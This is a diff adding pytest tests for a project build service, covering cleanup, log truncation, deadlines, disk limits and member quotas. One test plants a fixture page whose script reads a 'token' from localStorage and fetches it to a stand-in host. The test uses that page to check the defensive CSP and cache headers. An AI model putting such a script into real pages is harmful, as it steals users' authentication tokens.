@@ -10,6 +10,7 @@ network in CI.
 import asyncio
 import mimetypes
 import os
+import time
 import unicodedata
 from pathlib import Path
 
@@ -17,6 +18,7 @@ import pytest
 from sqlalchemy.orm.attributes import flag_modified
 
 from app import models, project_builders
+from app.main import _INERT_CONTENT_CSP
 from tests._member_roles import set_member_role
 
 
@@ -63,6 +65,29 @@ def _artifact(client, auth, project_id, artifact_id):
   return next(a for a in listed if a["id"] == artifact_id)
 
 
+@pytest.mark.parametrize("confined", [False, True])
+def test_builder_setup_failure_releases_temporary_folder(tmp_path, monkeypatch, confined):
+  import tempfile
+
+  monkeypatch.setattr(tempfile, "tempdir", str(tmp_path))
+  monkeypatch.setattr(project_builders, "_rooms_available", lambda: True)
+  monkeypatch.setattr(project_builders.build_confinement, "available", lambda: True)
+
+  def fail(*args, **kwargs):
+    assert list(tmp_path.glob("mobius-build-*"))
+    raise OSError("builder setup failed")
+
+  monkeypatch.setattr(project_builders, "_room_command", fail)
+  monkeypatch.setattr(project_builders.build_confinement, "confined_command", fail)
+  with pytest.raises(OSError, match="builder setup failed"):
+    asyncio.run(project_builders._run_provider_script(
+      script=tmp_path / "build", app_source=tmp_path, project_id="site",
+      root=tmp_path, source="index.html", output_dir=tmp_path / "output",
+      artifact_id="site", log_path=tmp_path / "log", confined=confined,
+    ))
+  assert not list(tmp_path.glob("mobius-build-*"))
+
+
 def test_provider_script_env_exposes_only_runtime_and_project_values(
   monkeypatch, tmp_path,
 ):
@@ -85,6 +110,37 @@ def test_provider_script_env_exposes_only_runtime_and_project_values(
   assert env["PROJECT_ARTIFACT_ID"] == "deck"
   assert "AGENT_TOKEN" not in env
   assert "GH_TOKEN" not in env
+
+
+@pytest.mark.parametrize("legacy", [False, True])
+def test_a_source_name_is_not_itself_an_output_template(client, auth, db, monkeypatch, legacy):
+  async def copy_builder(*, root, source, output_dir, log_path):
+    (output_dir / source).write_bytes((root / source).read_bytes())
+
+  monkeypatch.setitem(project_builders.BUILDERS, "website", copy_builder)
+  project = _make_project(client, auth)
+  source = "about-{stem}.html"
+  _write_file(client, auth, project, source, "<h1>About</h1>")
+  created = client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=auth,
+    json={"id": "site", "name": "Site", "builder": "website", "source": source},
+  )
+  assert created.status_code == 201
+  if legacy:
+    # A previous build registered its twice-expanded path before failing.
+    row = db.get(models.Project, project["id"])
+    row.artifacts_json[0]["output_rel"] = "artifacts/site/output/about-about-{stem}.html"
+    flag_modified(row, "artifacts_json")
+    db.commit()
+  asyncio.run(project_builders.run_build(project["id"], "site"))
+  built = _artifact(client, auth, project["id"], "site")
+  assert built["status"] == "ok" and built["has_output"]
+  assert built["output_rel"] == f"artifacts/site/output/{source}"
+
+
+def test_output_tokens_expand_once_even_when_the_filename_contains_one():
+  declaration = {"output": "{stem}/{source}"}
+  assert project_builders.output_entry(declaration, "a{stem}.md") == "a{stem}/a{stem}.md"
 
 
 def test_artifact_crud_validates_and_confines(client, auth):
@@ -137,6 +193,24 @@ def test_artifact_crud_validates_and_confines(client, auth):
   assert client.delete(
     f"/api/projects/{project['id']}/artifacts/website", headers=auth,
   ).status_code == 404
+
+
+@pytest.mark.parametrize("size", [7, 8, 9, 20])
+def test_builder_log_marks_only_discarded_output(tmp_path, monkeypatch, size):
+  monkeypatch.setattr(project_builders, "_LOG_MAX_BYTES", 8)
+  monkeypatch.setattr(project_builders, "_LOG_CHUNK", 4)
+
+  async def drain():
+    stream = asyncio.StreamReader()
+    stream.feed_data(b"x" * size)
+    stream.feed_eof()
+    with (tmp_path / "log").open("wb") as handle:
+      await project_builders._drain_to_log(stream, handle)
+    assert stream.at_eof()
+
+  asyncio.run(drain())
+  marker = b"\n...build log truncated...\n" if size > 8 else b""
+  assert (tmp_path / "log").read_bytes() == b"x" * min(size, 8) + marker
 
 
 def test_build_selection_reuses_only_the_same_source_and_builder(client, auth):
@@ -235,6 +309,47 @@ def test_accented_titles_fold_to_readable_ids_in_any_normalization():
   assert project_builders.ARTIFACT_ID_RE.fullmatch(unfoldable)
 
 
+@pytest.mark.parametrize("exit_seconds", [10, 100])
+def test_builder_deadline_includes_both_logging_and_exit(tmp_path, monkeypatch, exit_seconds):
+  from unittest.mock import AsyncMock, Mock
+
+  async def scenario():
+    loop = asyncio.get_running_loop()
+    clock = loop.time
+    elapsed = 0
+
+    async def close_output(_size):
+      nonlocal elapsed
+      elapsed += 100
+      return b""
+
+    async def finish():
+      nonlocal elapsed
+      elapsed += exit_seconds
+      await asyncio.sleep(0.01)  # let the loop deliver any expired deadline
+
+    proc = Mock(returncode=0)
+    proc.stdout.read = close_output
+    proc.wait = finish
+    stop = AsyncMock()
+    monkeypatch.setattr(loop, "time", lambda: clock() + elapsed)
+    monkeypatch.setattr(asyncio, "create_subprocess_exec", AsyncMock(return_value=proc))
+    monkeypatch.setattr(project_builders, "_BUILD_TIMEOUT_SECS", 180)
+    monkeypatch.setattr(project_builders, "_stop", stop)
+    build = project_builders._run_confined(
+      ["build"], script=Path("build"), root=tmp_path, env={}, log_path=tmp_path / "log",
+    )
+    if exit_seconds == 100:
+      with pytest.raises(RuntimeError, match="timed out"):
+        await build
+      stop.assert_awaited_once_with(proc)
+    else:
+      await build
+      stop.assert_not_awaited()
+
+  asyncio.run(scenario())
+
+
 def test_build_missing_source_records_error_not_500(client, auth, db):
   project = _make_project(client, auth)
   _write_file(client, auth, project, "index.html", "<h1>x</h1>")
@@ -299,6 +414,34 @@ def test_build_and_delete_conflict_with_a_live_task(client, auth):
   assert client.delete(
     f"/api/projects/{project['id']}/artifacts/website", headers=auth,
   ).status_code == 409
+
+
+def test_a_member_cannot_add_results_past_the_limit_but_the_owner_can(client, auth, monkeypatch):
+  project = _make_project(client, auth)
+  _write_file(client, auth, project, "index.html", "<h1>x</h1>")
+  member = _guest_headers(client, auth, project["id"], "editor")
+  monkeypatch.setattr(project_builders, "MEMBER_RESULTS_MAX", 1)
+  created = client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=member,
+    json={"name": "One", "builder": "website", "source": "index.html"},
+  )
+  assert created.status_code == 201, created.text
+  refused = client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=member,
+    json={"name": "Two", "builder": "website", "source": "index.html"},
+  )
+  assert refused.status_code == 409
+  assert refused.json()["detail"]["code"] == "results_limit"
+  # Reusing the result already there is not a new one.
+  reused = client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=member,
+    json={"name": "One", "builder": "website", "source": "index.html", "reuse_source": True},
+  )
+  assert reused.status_code == 200, reused.text
+  assert client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=auth,
+    json={"name": "Two", "builder": "website", "source": "index.html"},
+  ).status_code == 201
 
 
 def test_template_previews_auto_register_as_artifacts(client, auth, db):
@@ -404,6 +547,36 @@ def test_app_contributed_builder_runs_reviewed_script_and_serves_output(
   )
   assert output.status_code == 200, output.text
   assert output.text == "<h1>Project-owned</h1>"
+
+
+def test_built_page_opened_directly_runs_no_scripts_and_is_not_reused(
+  client, auth, db,
+):
+  # A project member can author this page. The shell only fetches it with the
+  # owner's Bearer header, but a browser can still open the URL top-level
+  # (a link, a cached copy), so the response itself must never run the page's
+  # scripts and must never be reused without an authenticated revalidation.
+  project = _make_project(client, auth)
+  _write_file(client, auth, project, "index.html", "<h1>Hi</h1>")
+  client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=auth,
+    json={"name": "Website", "builder": "website", "source": "index.html"},
+  )
+  output = _project_root(db, project["id"]) / "artifacts" / "website" / "output"
+  output.mkdir(parents=True)
+  (output / "index.html").write_text(
+    "<script>fetch('//x/?' + localStorage.getItem('token'))</script>",
+  )
+
+  served = client.get(
+    f"/api/projects/{project['id']}/artifacts/website/output/index.html",
+    headers=auth,
+  )
+
+  assert served.status_code == 200, served.text
+  assert served.headers["content-security-policy"] == _INERT_CONTENT_CSP
+  cache = {d.strip() for d in served.headers["cache-control"].split(",")}
+  assert {"private", "no-cache"} <= cache
 
 
 def _provider_project(client, auth, db, script_body):
@@ -728,6 +901,26 @@ def test_a_shared_projects_build_fails_closed_without_rooms(
   assert _artifact(client, auth, project["id"], "deck")["status"] == "error"
 
 
+def test_builder_error_with_undecodable_filename_still_finishes(client, auth, db, monkeypatch):
+  async def fail(**kwargs):
+    raise RuntimeError("Cannot copy " + os.fsdecode(b"photo-\xff"))
+
+  project = _make_project(client, auth)
+  _create_site(client, auth, project)
+  monkeypatch.setitem(project_builders.BUILDERS, "website", fail)
+  asyncio.run(project_builders.run_build(project["id"], "site"))
+
+  log = _project_root(db, project["id"]) / "artifacts/site/build.log"
+  assert r"Cannot copy photo-\udcff" in log.read_text(encoding="utf-8")
+  assert _artifact(client, auth, project["id"], "site")["status"] == "error"
+
+
+def test_builder_initial_log_preserves_readable_text_around_invalid_bytes(tmp_path):
+  path = tmp_path / "build.log"
+  project_builders._write_log(path, "Résumé: \udcff\n")
+  assert path.read_text(encoding="utf-8") == "Résumé: \\udcff\n"
+
+
 def test_malformed_artifacts_json_never_500s(client, auth, db):
   project = _make_project(client, auth)
   row = db.get(models.Project, project["id"])
@@ -913,6 +1106,38 @@ def test_interrupted_rebuild_keeps_last_good_output_and_allows_retry(
   assert (current["status"], current["has_output"], current["out_of_date"]) == (
     "ok", True, False,
   )
+
+
+def test_rebuild_stays_successful_if_old_output_cleanup_fails(client, auth, db, monkeypatch):
+  async def copy_builder(*, root, source, output_dir, log_path):
+    (output_dir / source).write_bytes((root / source).read_bytes())
+
+  monkeypatch.setitem(project_builders.BUILDERS, "website", copy_builder)
+  project = _make_project(client, auth)
+  _create_site(client, auth, project)
+  project_id = project["id"]
+  root = _project_root(db, project_id)
+  site = root / "artifacts" / "site"
+  asyncio.run(project_builders.run_build(project_id, "site"))
+  (root / "index.html").write_text("replacement")
+  remove = project_builders.remove_entry
+
+  def busy(folder, name):
+    if name == "output-previous" and (site / name).exists():
+      raise OSError("old output busy")
+    remove(folder, name)
+
+  with monkeypatch.context() as patch:
+    patch.setattr(project_builders, "remove_entry", busy)
+    asyncio.run(project_builders.run_build(project_id, "site"))
+  assert (site / "output/index.html").read_text() == "replacement"
+  assert (site / "output-previous").exists()
+  entry = _artifact(client, auth, project_id, "site")
+  assert (entry["status"], entry["out_of_date"]) == ("ok", False)
+
+  asyncio.run(project_builders.run_build(project_id, "site"))
+  assert not (site / "output-previous").exists()
+  assert _artifact(client, auth, project_id, "site")["status"] == "ok"
 
 
 def test_source_edit_during_build_leaves_successful_output_out_of_date(
@@ -1203,3 +1428,95 @@ def test_build_output_leaves_out_what_the_gitignore_holds_back(client, auth, db)
   assert (out / ".gitignore").is_file()
   assert not (out / "hidden").exists()
   assert not (out / "keys.secret").exists()
+
+
+def _website_build(client, auth, project, monkeypatch, room):
+  """Register and run an in-process ``website`` build, ``room`` answering
+  whether the data volume has room each time it is asked."""
+  ran = []
+
+  async def builder(*, root, source, output_dir, log_path, room=None):
+    ran.append(source)
+    (output_dir / source).write_text((root / source).read_text())
+
+  monkeypatch.setitem(project_builders.BUILDERS, "website", builder)
+  monkeypatch.setattr(project_builders, "_disk_has_room", room)
+  created = client.post(
+    f"/api/projects/{project['id']}/artifacts", headers=auth,
+    json={"name": "Website", "builder": "website", "source": "index.html"},
+  )
+  assert created.status_code == 201, created.text
+  asyncio.run(project_builders.run_build(project["id"], "website"))
+  return ran
+
+
+def test_a_shared_projects_build_does_not_start_without_room(client, auth, monkeypatch):
+  project = _make_project(client, auth)
+  _write_file(client, auth, project, "index.html", "<h1>x</h1>")
+  _share(client, auth, project["id"])
+
+  ran = _website_build(client, auth, project, monkeypatch, lambda: False)
+
+  assert ran == []
+  assert _artifact(client, auth, project["id"], "website")["status"] == "error"
+  log = client.get(f"/api/projects/{project['id']}/artifacts/website/log", headers=auth).json()["log"]
+  assert project_builders.LOW_DISK_BUILD in log
+
+
+def test_a_shared_projects_build_output_is_not_kept_once_the_disk_runs_low(
+  client, auth, monkeypatch,
+):
+  project = _make_project(client, auth)
+  _write_file(client, auth, project, "index.html", "<h1>x</h1>")
+  _share(client, auth, project["id"])
+  answers = iter([True, False])
+
+  ran = _website_build(client, auth, project, monkeypatch, lambda: next(answers))
+
+  assert ran == ["index.html"]
+  assert _artifact(client, auth, project["id"], "website")["status"] == "error"
+  assert client.get(
+    f"/api/projects/{project['id']}/artifacts/website/output/index.html", headers=auth,
+  ).status_code == 404
+  staging = Path(os.environ["DATA_DIR"]) / "run" / "project-builds"
+  assert not any(staging.iterdir())
+
+
+def test_the_owners_own_projects_build_is_not_held_to_the_disk_line(client, auth, monkeypatch):
+  project = _make_project(client, auth)
+  _write_file(client, auth, project, "index.html", "<h1>x</h1>")
+
+  ran = _website_build(client, auth, project, monkeypatch, lambda: False)
+
+  assert ran == ["index.html"]
+  assert _artifact(client, auth, project["id"], "website")["status"] == "ok"
+
+
+def test_a_shared_build_is_stopped_when_the_disk_runs_low(monkeypatch, tmp_path):
+  """A build writing without end is stopped once the volume falls below its
+  line, not left to fill it until its timeout."""
+  monkeypatch.setattr(project_builders, "_ROOM_CHECK_SECS", 0.05)
+  monkeypatch.setattr(project_builders, "_disk_has_room", lambda: False)
+  begun = time.monotonic()
+
+  with pytest.raises(RuntimeError, match="low on disk space"):
+    asyncio.run(project_builders._run_confined(
+      ["bash", "-c", "sleep 30"], script=tmp_path / "build.sh", root=tmp_path,
+      env={"PATH": os.environ["PATH"]}, log_path=tmp_path / "build.log", watch_disk=True,
+    ))
+
+  assert time.monotonic() - begun < 10
+
+
+def test_a_shared_app_builds_copy_of_the_project_stops_at_the_room_it_has(tmp_path):
+  """The in-process builder's copy is bounded before it writes, not only
+  checked after: a file that would take it past the room above the reserve
+  is never copied."""
+  root, out = tmp_path / "project", tmp_path / "out"
+  (root / "src").mkdir(parents=True)
+  (root / "a.txt").write_bytes(b"a" * 100)
+  (root / "src" / "big.bin").write_bytes(b"b" * 1000)
+  with pytest.raises(RuntimeError, match="low on disk space"):
+    project_builders._copy_project_sources(root, out, room=500)
+  assert not (out / "src" / "big.bin").exists()
+  assert project_builders._copy_project_sources(root, tmp_path / "all", room=2000) == 2
